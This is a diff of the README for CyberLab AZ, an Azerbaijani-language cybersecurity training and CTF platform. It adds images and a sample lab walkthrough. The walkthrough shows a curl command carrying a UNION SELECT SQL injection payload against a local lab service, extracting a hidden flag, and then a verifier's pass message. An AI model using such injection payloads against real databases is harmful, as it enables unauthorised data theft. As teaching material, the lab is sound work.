@@ -1,16 +1,8 @@
 <div align="center">
 
-<br />
+<img src="docs/assets/banner.svg" alt="CyberLab AZ Banner" width="100%" />
 
-# 🛡️ CyberLab AZ
-
-### Azərbaycan dilində praktiki **Kibertəhlükəsizlik Öyrənmə** və **CTF Platforması**
-
-0 biliklə başlayan istifadəçini addım-addım  
-**Foundations → Blue Team → Red Team → Purple Team** səviyyəsinə çatdıran  
-izolyasiyalı laboratoriya, `xterm.js` terminal və dinamik HMAC flag platforması.
-
-<br />
+<br /><br />
 
 ![Laravel 13](https://img.shields.io/badge/Laravel-13-FF2D20?style=for-the-badge&logo=laravel&logoColor=white)
 ![FastAPI](https://img.shields.io/badge/FastAPI-Python%203.12-009688?style=for-the-badge&logo=fastapi&logoColor=white)
@@ -190,6 +182,10 @@ TLS nümunə konfiqurasiyası: [`infra/nginx/tls.conf.example`](infra/nginx/tls.
 
 ## 🗺️ Kurikulum (`M00–M30`)
 
+<p align="center">
+  <img src="docs/assets/roadmap.svg" alt="CyberLab AZ 5-Mərhələli Kurikulum Yol Xəritəsi" width="100%" />
+</p>
+
 | Phase | Modullar | Dərs | Əsas Mövzular |
 | :--- | :--- | :---: | :--- |
 | **PHASE 1** | `M00` | **4** | Kompüter, say sistemləri, boot/firmware, virtualizasiya |
@@ -233,6 +229,25 @@ docker-compose.yml    # Əsas Compose faylı
 ```
 
 </details>
+
+---
+
+## 🧪 Canlı Lab Nümunəsi (`M21-L02` — SQL Injection)
+
+```bash
+# 1. İzolyasiyalı m20-redteam konteynerində yerli hədəfi yoxla
+student@cyberlab-m21-l02:/lab/workspace$ curl -s http://127.0.0.1:8088/health
+{"status": "ok"}
+
+# 2. UNION SELECT ilə INTERNAL_VAULT qeydini çıxar və workspace-ə yaz
+student@cyberlab-m21-l02:/lab/workspace$ curl -sgG "http://127.0.0.1:8088/search" \
+  --data-urlencode "q=' UNION SELECT id, secret_note FROM products WHERE name='INTERNAL_VAULT'--" \
+  | jq -r '.results[][1]' | grep -o 'FLAG{[^}]*}' > /lab/workspace/answer.txt
+
+# 3. Kənar Orchestrator yoxlaması (verify.py konteynerin XARİCİNDƏ icra olunur)
+✓ PASS: Live SQL Injection yoxlaması uğurla keçdi!
+→ Dinamik flagınız: CYBERLAB{ctf-m21-l02_••••••••••••••••}
+```
 
 ---
 
